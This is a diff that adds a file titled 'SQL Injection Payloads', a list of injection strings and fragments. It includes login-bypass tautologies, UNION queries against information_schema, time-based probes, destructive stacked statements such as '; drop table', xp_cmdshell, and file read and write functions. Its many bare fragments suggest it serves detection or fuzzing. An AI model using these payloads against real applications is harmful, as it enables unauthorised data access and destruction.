@@ -1,0 +1,84 @@
+# SQL Injection Payloads
+' or 1=1
+" or 1=1
+' or '1'='1
+' or 'x'='x
+" or "x"="x
+' or 1=1--
+' or 1=1#
+' or 1=1/*
+admin'--
+admin' #
+admin'/*
+') or ('1'='1
+')) or (('1'='1
+'--
+"--
+--
+#
+/*
+union select
+union all select
+union select null
+union select 1,2,3
+' union select 1,database()--
+' union select table_name from information_schema.tables--
+order by 1--
+group by 1--
+extractvalue(
+updatexml(
+floor(rand()
+exp(~(select
+geometrycollection(
+multipoint(
+and 1=1
+and 1=2
+and sleep(
+and benchmark(
+' and '1'='1
+' and '1'='2
+1' and 1=(select count(*) from
+sleep(
+benchmark(
+waitfor delay
+pg_sleep(
+dbms_pipe.receive_message
+'; drop table
+'; insert into
+'; update
+'; delete from
+'; exec(
+'; execute(
+'; xp_cmdshell
+select * from
+select 1 from
+insert into
+update set
+delete from
+drop table
+drop database
+create table
+alter table
+truncate table
+information_schema
+sys.tables
+sysobjects
+syscolumns
+pg_tables
+pg_user
+char(
+concat(
+group_concat(
+hex(
+unhex(
+0x
+%27
+%22
+%2527
+load_file(
+outfile
+dumpfile
+into outfile
+xp_cmdshell
+openrowset
+opendatasource
